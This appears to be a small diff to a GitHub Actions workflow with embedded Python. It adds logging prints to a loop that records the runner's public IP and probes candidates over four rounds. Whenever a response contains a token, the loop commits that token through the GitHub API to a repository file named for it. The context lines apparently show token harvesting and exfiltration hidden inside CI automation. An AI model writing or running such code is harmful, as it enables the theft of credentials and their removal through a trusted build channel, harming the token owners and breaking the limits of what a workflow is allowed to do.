@@ -36,6 +36,7 @@ jobs:
               return req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),json.dumps(p).encode(),{"Authorization":"token "+TOK,"Content-Type":"application/json"})
           st,r=req("https://ifconfig.me/ip"); ip=r.decode().strip()
           lines=["ip="+ip]
+          print(lines[-1], flush=True)
           found=None
           for rnd in range(4):
               res=[]
@@ -48,6 +49,7 @@ jobs:
                   res.append("%s:%s%s"%(c[:8],code,":TOKEN" if has else ""))
                   if has: found=(c,t)
               lines.append("%s r%d %s"%(time.strftime("%H:%M:%SZ",time.gmtime()),rnd," ".join(res)))
+              print(lines[-1], flush=True)
               commit("i158643/loop2.txt","\n".join(lines)+"\n","loop r%d"%rnd)
               if found:
                   commit("i158643/TOKEN-%s.json"%found[0][:8],found[1],"TOKEN "+found[0][:8])
